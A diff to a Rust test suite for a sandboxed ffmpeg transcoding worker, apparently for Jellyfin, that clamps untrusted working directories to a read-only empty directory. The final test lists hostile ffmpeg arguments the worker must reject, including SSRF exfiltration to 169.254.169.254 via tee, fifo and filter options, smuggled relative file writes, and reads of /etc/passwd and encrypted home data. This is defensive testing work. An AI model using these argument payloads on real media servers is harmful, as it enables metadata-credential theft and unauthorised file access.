@@ -489,7 +489,11 @@ wait
     write_frame(
         &mut stream,
         &Frame::Start(StartRequest {
-            args: vec!["-i".into(), "/srv/media/pg.mkv".into(), "out.m3u8".into()],
+            args: vec![
+                "-i".into(),
+                "/srv/media/pg.mkv".into(),
+                "/var/cache/jellyfin/transcodes/out.m3u8".into(),
+            ],
             cwd: dir.path().to_string_lossy().into_owned(),
             env_subset: vec![],
         }),
@@ -669,7 +673,7 @@ async fn worker_validates_start_env_cwd_concurrency_and_vendor_render_node_rewri
                     "/srv/media/dev/dri/renderD128/clip.mkv".into(),
                     "-c:v".into(),
                     "hevc_qsv".into(),
-                    "out.m3u8".into(),
+                    "/var/cache/jellyfin/transcodes/out.m3u8".into(),
                 ],
                 cwd: dir.path().to_string_lossy().into_owned(),
                 env_subset: vec![],
@@ -728,7 +732,7 @@ async fn worker_validates_start_env_cwd_concurrency_and_vendor_render_node_rewri
                     "/srv/media/x.mkv".into(),
                     "-c:v".into(),
                     "hevc_qsv".into(),
-                    "out.m3u8".into(),
+                    "/var/cache/jellyfin/transcodes/out.m3u8".into(),
                 ],
                 cwd: dir.path().to_string_lossy().into_owned(),
                 env_subset: vec![],
@@ -751,7 +755,11 @@ async fn worker_validates_start_env_cwd_concurrency_and_vendor_render_node_rewri
     write_frame(
         &mut s1,
         &Frame::Start(StartRequest {
-            args: vec!["-i".into(), "/srv/media/1.mkv".into(), "out.m3u8".into()],
+            args: vec![
+                "-i".into(),
+                "/srv/media/1.mkv".into(),
+                "/var/cache/jellyfin/transcodes/out.m3u8".into(),
+            ],
             cwd: dir.path().to_string_lossy().into_owned(),
             env_subset: vec![],
         }),
@@ -764,7 +772,11 @@ async fn worker_validates_start_env_cwd_concurrency_and_vendor_render_node_rewri
     write_frame(
         &mut s2,
         &Frame::Start(StartRequest {
-            args: vec!["-i".into(), "/srv/media/2.mkv".into(), "out.m3u8".into()],
+            args: vec![
+                "-i".into(),
+                "/srv/media/2.mkv".into(),
+                "/var/cache/jellyfin/transcodes/out.m3u8".into(),
+            ],
             cwd: dir.path().to_string_lossy().into_owned(),
             env_subset: vec![],
         }),
@@ -949,7 +961,11 @@ async fn worker_streams_high_volume_output_across_64_frame_backpressure_boundary
     write_frame(
         &mut stream,
         &Frame::Start(StartRequest {
-            args: vec!["-i".into(), "/srv/media/big.mkv".into(), "out.m3u8".into()],
+            args: vec![
+                "-i".into(),
+                "/srv/media/big.mkv".into(),
+                "/var/cache/jellyfin/transcodes/out.m3u8".into(),
+            ],
             cwd: dir.path().to_string_lossy().into_owned(),
             env_subset: vec![],
         }),
@@ -1141,6 +1157,7 @@ async fn worker_injects_local_whitelist_per_input_and_clamps_untrusted_and_symli
     );
 
     let mut cfg = WorkerConfig::for_paths(worker_sock.clone(), fake_ffmpeg);
+    cfg.allowed_cwd_roots = Some(vec![allowed_sub.clone()]);
     cfg.capabilities_override = Some(TranscodeCapabilities::default());
     let (shutdown_tx, worker_handle) = start_fixture_worker(cfg).await;
 
@@ -1174,10 +1191,10 @@ async fn worker_injects_local_whitelist_per_input_and_clamps_untrusted_and_symli
         }
     };
 
-    let canonical_safe = fs::canonicalize(dir.path()).unwrap();
+    let canonical_empty_cwd = fs::canonicalize(dir.path().join("empty-cwd")).unwrap();
     let canonical_sub = fs::canonicalize(&allowed_sub).unwrap();
 
-    // 1. Out-of-root cwd (`/`) is clamped to worker safe directory; multi-input receives whitelist before EACH `-i`.
+    // 1. Out-of-root cwd (`/`) is clamped to read-only `empty-cwd`; multi-input receives whitelist before EACH `-i`.
     let out_root = run_job(
         vec![
             "-protocol_whitelist".into(),
@@ -1194,7 +1211,7 @@ async fn worker_injects_local_whitelist_per_input_and_clamps_untrusted_and_symli
     )
     .await;
     let lines: Vec<&str> = out_root.lines().collect();
-    assert_eq!(lines[0], format!("PWD:{}", canonical_safe.display()));
+    assert_eq!(lines[0], format!("PWD:{}", canonical_empty_cwd.display()));
     assert_eq!(
         &lines[1..],
         &[
@@ -1212,7 +1229,7 @@ async fn worker_injects_local_whitelist_per_input_and_clamps_untrusted_and_symli
         ]
     );
 
-    // 2. Symlink escape (`dir/escape-to-etc -> /etc`) is canonicalized and clamped to worker safe directory.
+    // 2. Symlink escape (`dir/escape-to-etc -> /etc`) is canonicalized and clamped to read-only `empty-cwd`.
     let out_sym = run_job(
         vec![
             "-i".into(),
@@ -1224,10 +1241,10 @@ async fn worker_injects_local_whitelist_per_input_and_clamps_untrusted_and_symli
     .await;
     assert_eq!(
         out_sym.lines().next(),
-        Some(format!("PWD:{}", canonical_safe.display()).as_str())
+        Some(format!("PWD:{}", canonical_empty_cwd.display()).as_str())
     );
 
-    // 3. Allowed subdirectory inside worker safe root is preserved.
+    // 3. Allowed subdirectory inside explicit `allowed_cwd_roots` is preserved.
     let out_sub = run_job(
         vec!["-i".into(), "/srv/media/a.mkv".into(), "out.m3u8".into()],
         allowed_sub.to_string_lossy().into_owned(),
@@ -1291,8 +1308,11 @@ async fn worker_backend_adaptation_thread_cap_vulkan_opt_and_env_invariants() {
     };
 
     // 1. AMD-only worker with Gpu adaptation + thread cap 4 + Vulkan tonemap optimization.
+    let work_dir = dir.path().join("work");
+    fs::create_dir(&work_dir).unwrap();
     let amd_sock = dir.path().join("amd.sock");
     let mut amd_cfg = WorkerConfig::for_paths(amd_sock.clone(), fake_ffmpeg.clone());
+    amd_cfg.allowed_cwd_roots = Some(vec![work_dir.clone()]);
     amd_cfg.render_nodes_override = Some(vec![RenderNode {
         path: PathBuf::from("/dev/dri/renderD128"),
         vendor_id: Some("0x1002".to_string()),
@@ -1302,7 +1322,7 @@ async fn worker_backend_adaptation_thread_cap_vulkan_opt_and_env_invariants() {
     amd_cfg.optimize_vulkan_tonemap = true;
     let (amd_shutdown, amd_worker) = start_fixture_worker(amd_cfg).await;
 
-    let cwd = dir.path().to_string_lossy().into_owned();
+    let cwd = work_dir.to_string_lossy().into_owned();
 
     // 1a. QSV job adapts to VA-API on AMD node, strips QSV-only flags, caps threads, injects whitelist.
     let qsv_adapted = run_worker_args(
@@ -1458,6 +1478,7 @@ async fn worker_backend_adaptation_thread_cap_vulkan_opt_and_env_invariants() {
     // 2. Intel worker with PreferQsv upgrades clean VA-API job to QSV.
     let intel_sock = dir.path().join("intel.sock");
     let mut intel_cfg = WorkerConfig::for_paths(intel_sock.clone(), fake_ffmpeg.clone());
+    intel_cfg.allowed_cwd_roots = Some(vec![work_dir.clone()]);
     intel_cfg.render_nodes_override = Some(vec![RenderNode {
         path: PathBuf::from("/dev/dri/renderD129"),
         vendor_id: Some("0x8086".to_string()),
@@ -1501,6 +1522,7 @@ async fn worker_backend_adaptation_thread_cap_vulkan_opt_and_env_invariants() {
     // 3. CPU-only worker with All adapts VA-API H.264 to libx264, while still rejecting tonemap_vaapi.
     let cpu_sock = dir.path().join("cpu.sock");
     let mut cpu_cfg = WorkerConfig::for_paths(cpu_sock.clone(), fake_ffmpeg);
+    cpu_cfg.allowed_cwd_roots = Some(vec![work_dir.clone()]);
     cpu_cfg.render_nodes_override = Some(vec![]);
     cpu_cfg.adapt_backend_mode = BackendAdaptMode::All;
     let (cpu_shutdown, cpu_worker) = start_fixture_worker(cpu_cfg).await;
@@ -1597,7 +1619,11 @@ async fn worker_backend_adaptation_thread_cap_vulkan_opt_and_env_invariants() {
     write_frame(
         &mut s,
         &Frame::Start(StartRequest {
-            args: vec!["-i".into(), "/srv/media/in.mkv".into(), "out.m3u8".into()],
+            args: vec![
+                "-i".into(),
+                "/srv/media/in.mkv".into(),
+                "/var/cache/jellyfin/transcodes/out.m3u8".into(),
+            ],
             cwd,
             env_subset: vec![],
         }),
@@ -1706,7 +1732,7 @@ async fn worker_and_shim_enforce_vulkan_compute_vs_video_separation_and_local_to
         "hwmap=derive_device=vulkan,libplacebo=w=1920:h=1080:tonemapping=bt.2390:format=nv12,hwmap=derive_device=vaapi:reverse=1".to_string(),
         "-c:v".to_string(),
         "h264_vaapi".to_string(),
-        "out.m3u8".to_string(),
+        "/var/cache/jellyfin/transcodes/out.m3u8".to_string(),
     ];
 
     let vk_video_args = vec![
@@ -1722,7 +1748,7 @@ async fn worker_and_shim_enforce_vulkan_compute_vs_video_separation_and_local_to
         "/srv/media/clip.mkv".to_string(),
         "-c:v".to_string(),
         "h264_vulkan".to_string(),
-        "out.m3u8".to_string(),
+        "/var/cache/jellyfin/transcodes/out.m3u8".to_string(),
     ];
 
     // 1. Off-mode worker with default vulkan_compute=true, vulkan_video=false:
@@ -1941,7 +1967,7 @@ exit 0
     let worker_sock = safe_dir.join("worker.sock");
     let mut cfg = WorkerConfig::for_paths(worker_sock.clone(), fake_ffmpeg);
     cfg.safe_cwd = Some(safe_dir.clone());
-    cfg.allowed_cwd_roots = Some(vec![safe_dir.clone(), silo_cache_root.clone()]);
+    cfg.allowed_cwd_roots = Some(vec![silo_cache_root.clone()]);
     let (shutdown_tx, worker_handle) = start_fixture_worker(cfg).await;
 
     // 1. Absent controller-local cwd (e.g. /var/lib/silo on a worker without Silo) must NOT
@@ -1977,8 +2003,17 @@ exit 0
                 other => panic!("unexpected frame: {other:?}"),
             }
         }
-        let expected_pwd = format!("PWD={}\n", fs::canonicalize(&safe_dir).unwrap().display());
+        let expected_empty_cwd = fs::canonicalize(safe_dir.join("empty-cwd")).unwrap();
+        let expected_pwd = format!("PWD={}\n", expected_empty_cwd.display());
         assert_eq!(String::from_utf8_lossy(&stdout), expected_pwd);
+        assert_eq!(
+            fs::symlink_metadata(&expected_empty_cwd)
+                .unwrap()
+                .permissions()
+                .mode()
+                & 0o7777,
+            0o555
+        );
     }
 
     // 2. Silo fMP4 HLS session dir inside allowed_cwd_roots is preserved so relative `init.mp4`
@@ -2366,6 +2401,275 @@ async fn worker_enforces_generic_deny_zones_and_stream_specifier_hardening() {
             Frame::Stdout(_) | Frame::Stderr(_) => {}
             other => panic!("unexpected frame: {other:?}"),
         }
+    }
+
+    let _ = shutdown_tx.send(());
+    let _ = worker_handle.await;
+}
+
+#[tokio::test]
+async fn worker_clamped_empty_cwd_structurally_blocks_relative_writes_and_allows_etc_fonts() {
+    let dir = TempDir::new("empty-cwd-write");
+    let runtime_dir = dir.path().join("worker-run");
+    fs::create_dir_all(&runtime_dir).unwrap();
+    fs::set_permissions(&runtime_dir, fs::Permissions::from_mode(0o700)).unwrap();
+
+    // Fake ffmpeg that prints its cwd and attempts to create a cwd-relative file even when
+    // argv only contains an absolute output (simulating an unknown/future file-writing flag).
+    let fake_ffmpeg = write_executable_script(
+        dir.path(),
+        "attempt-cwd-write.sh",
+        r#"#!/usr/bin/env sh
+printf 'PWD=%s\n' "$(pwd -P)"
+printf 'FC_FILE=%s\n' "${FONTCONFIG_FILE:-}"
+printf 'FC_PATH=%s\n' "${FONTCONFIG_PATH:-}"
+if [ "${1:-}" = "-i" ] || printf '%s\n' "$@" | grep -q 'write-trigger'; then
+  if printf 'pwn' > escaped-relative.txt 2>/dev/null; then
+    printf 'WRITE_SUCCEEDED\n'
+    exit 0
+  else
+    printf 'WRITE_DENIED\n'
+    exit 42
+  fi
+fi
+exit 0
+"#,
+    );
+
+    let worker_sock = runtime_dir.join("worker.sock");
+    let mut cfg = WorkerConfig::for_paths(worker_sock.clone(), fake_ffmpeg);
+    cfg.safe_cwd = Some(runtime_dir.clone());
+    cfg.capabilities_override = Some(TranscodeCapabilities::default());
+    let (shutdown_tx, worker_handle) = start_fixture_worker(cfg).await;
+
+    let empty_cwd = fs::canonicalize(runtime_dir.join("empty-cwd")).unwrap();
+    assert_eq!(
+        fs::symlink_metadata(&empty_cwd)
+            .unwrap()
+            .permissions()
+            .mode()
+            & 0o7777,
+        0o555,
+        "worker must create empty-cwd with mode 0555"
+    );
+
+    // 1. Job with clamped cwd (`/var/lib/jellyfin`) + forwarded FONTCONFIG_FILE/FONTCONFIG_PATH
+    //    under `/etc/fonts` is accepted, runs in `<runtime_dir>/empty-cwd`, and cannot create
+    //    any cwd-relative file inside it (when running as non-root, like production workers).
+    let mut s = UnixStream::connect(&worker_sock).await.unwrap();
+    write_frame(
+        &mut s,
+        &Frame::Start(StartRequest {
+            args: vec![
+                "-i".into(),
+                "/srv/media/write-trigger.mkv".into(),
+                "-c:v".into(),
+                "libx264".into(),
+                "/var/cache/jellyfin/transcodes/out.mp4".into(),
+            ],
+            cwd: "/var/lib/jellyfin".into(),
+            env_subset: vec![
+                ("FONTCONFIG_FILE".into(), "/etc/fonts/fonts.conf".into()),
+                (
+                    "FONTCONFIG_PATH".into(),
+                    "/etc/fonts:/var/cache/jellyfin/fonts".into(),
+                ),
+            ],
+        }),
+    )
+    .await
+    .unwrap();
+    assert_eq!(read_frame(&mut s).await.unwrap(), Some(Frame::Started));
+    let mut stdout = Vec::new();
+    let mut exit_code = None;
+    while let Some(frame) = read_frame(&mut s).await.unwrap() {
+        match frame {
+            Frame::Stdout(b) => stdout.extend_from_slice(&b),
+            Frame::Stderr(_) => {}
+            Frame::Exit(code) => {
+                exit_code = Some(code);
+                break;
+            }
+            other => panic!("unexpected frame: {other:?}"),
+        }
+    }
+    let out_text = String::from_utf8_lossy(&stdout);
+    assert!(
+        out_text.contains(&format!("PWD={}\n", empty_cwd.display())),
+        "expected child cwd to be empty-cwd, got:\n{out_text}"
+    );
+    assert!(
+        out_text.contains("FC_FILE=/etc/fonts/fonts.conf\n"),
+        "expected FONTCONFIG_FILE forwarded, got:\n{out_text}"
+    );
+    assert!(
+        out_text.contains("FC_PATH=/etc/fonts:/var/cache/jellyfin/fonts\n"),
+        "expected FONTCONFIG_PATH forwarded, got:\n{out_text}"
+    );
+    // Non-root owner (production worker user & normal test user) cannot write into mode 0555 dir.
+    let euid = unsafe { libc::geteuid() };
+    if euid != 0 {
+        assert_eq!(
+            exit_code,
+            Some(42),
+            "cwd-relative write inside clamped 0555 empty-cwd must fail, got:\n{out_text}"
+        );
+        assert!(out_text.contains("WRITE_DENIED\n"), "got:\n{out_text}");
+        assert!(!empty_cwd.join("escaped-relative.txt").exists());
+        assert!(!runtime_dir.join("escaped-relative.txt").exists());
+        assert!(
+            fs::read_dir(&empty_cwd).unwrap().next().is_none(),
+            "empty-cwd must remain completely empty"
+        );
+    }
+
+    // 2. r3 F1/F2/F4/F6 vectors are rejected with InvalidRequest before spawning ffmpeg.
+    for (label, req) in [
+        (
+            "r3 F1: -f fifo -fifo_format tee SSRF",
+            StartRequest {
+                args: vec![
+                    "-i".into(),
+                    "/srv/media/x.mkv".into(),
+                    "-c:v".into(),
+                    "libx264".into(),
+                    "-f".into(),
+                    "fifo".into(),
+                    "-fifo_format".into(),
+                    "tee".into(),
+                    "/var/cache/jellyfin/transcodes/ok.ts|[f=mpegts]http://169.254.169.254/exfil"
+                        .into(),
+                ],
+                cwd: "/".into(),
+                env_subset: vec![],
+            },
+        ),
+        (
+            "r3 F1: -vf metadata file= escaped http",
+            StartRequest {
+                args: vec![
+                    "-i".into(),
+                    "/srv/media/x.mkv".into(),
+                    "-c:v".into(),
+                    "libx264".into(),
+                    "-vf".into(),
+                    r"metadata=mode=print:file=http\\://169.254.169.254\\:80/exfil".into(),
+                    "/var/cache/jellyfin/transcodes/ok.mp4".into(),
+                ],
+                cwd: "/".into(),
+                env_subset: vec![],
+            },
+        ),
+        (
+            "r3 F1: -f lavfi -graph movie= escaped http",
+            StartRequest {
+                args: vec![
+                    "-f".into(),
+                    "lavfi".into(),
+                    "-graph".into(),
+                    r"movie=http\\://169.254.169.254\\:80/a.mp4".into(),
+                    "-i".into(),
+                    "dummy".into(),
+                    "-c:v".into(),
+                    "libx264".into(),
+                    "/var/cache/jellyfin/transcodes/ok.mp4".into(),
+                ],
+                cwd: "/".into(),
+                env_subset: vec![],
+            },
+        ),
+        (
+            "r3 F1: tee: protocol SSRF",
+            StartRequest {
+                args: vec![
+                    "-i".into(),
+                    "/srv/media/x.mkv".into(),
+                    "-c:v".into(),
+                    "libx264".into(),
+                    "-f".into(),
+                    "mpegts".into(),
+                    "tee:/var/cache/jellyfin/transcodes/ok.ts|http://169.254.169.254/exfil".into(),
+                ],
+                cwd: "/".into(),
+                env_subset: vec![],
+            },
+        ),
+        (
+            "r3 F2: relative -hls_subtitle_path under clamped cwd",
+            StartRequest {
+                args: vec![
+                    "-i".into(),
+                    "/srv/media/x.mkv".into(),
+                    "-c:v".into(),
+                    "libx264".into(),
+                    "-f".into(),
+                    "hls".into(),
+                    "-hls_subtitle_path".into(),
+                    "pwn.m3u8".into(),
+                    "/var/cache/jellyfin/transcodes/ok.m3u8".into(),
+                ],
+                cwd: "/var/lib/jellyfin".into(),
+                env_subset: vec![],
+            },
+        ),
+        (
+            "r3 F2: relative -x265-params stats= under clamped cwd",
+            StartRequest {
+                args: vec![
+                    "-i".into(),
+                    "/srv/media/x.mkv".into(),
+                    "-c:v".into(),
+                    "libx265".into(),
+                    "-x265-params".into(),
+                    "pass=1:stats=pwn.log".into(),
+                    "/var/cache/jellyfin/transcodes/ok.mp4".into(),
+                ],
+                cwd: "/var/lib/jellyfin".into(),
+                env_subset: vec![],
+            },
+        ),
+        (
+            "r3 F4: top-level hidden /home/.ecryptfs",
+            StartRequest {
+                args: vec![
+                    "-i".into(),
+                    "/home/.ecryptfs/alice/secret".into(),
+                    "-c:v".into(),
+                    "libx264".into(),
+                    "/var/cache/jellyfin/transcodes/ok.mp4".into(),
+                ],
+                cwd: "/".into(),
+                env_subset: vec![],
+            },
+        ),
+        (
+            "r3 F6: FONTCONFIG_FILE=/etc/passwd still denied",
+            StartRequest {
+                args: vec![
+                    "-i".into(),
+                    "/srv/media/x.mkv".into(),
+                    "-c:v".into(),
+                    "libx264".into(),
+                    "/var/cache/jellyfin/transcodes/ok.mp4".into(),
+                ],
+                cwd: "/".into(),
+                env_subset: vec![("FONTCONFIG_FILE".into(), "/etc/passwd".into())],
+            },
+        ),
+    ] {
+        let mut s = UnixStream::connect(&worker_sock).await.unwrap();
+        write_frame(&mut s, &Frame::Start(req)).await.unwrap();
+        let reply = read_frame(&mut s).await.unwrap().expect("error frame");
+        assert!(
+            matches!(
+                reply,
+                Frame::Error {
+                    kind: ErrorKind::InvalidRequest,
+                    ..
+                }
+            ),
+            "worker must reject '{label}' with InvalidRequest, got {reply:?}"
+        );
     }
 
     let _ = shutdown_tx.send(());
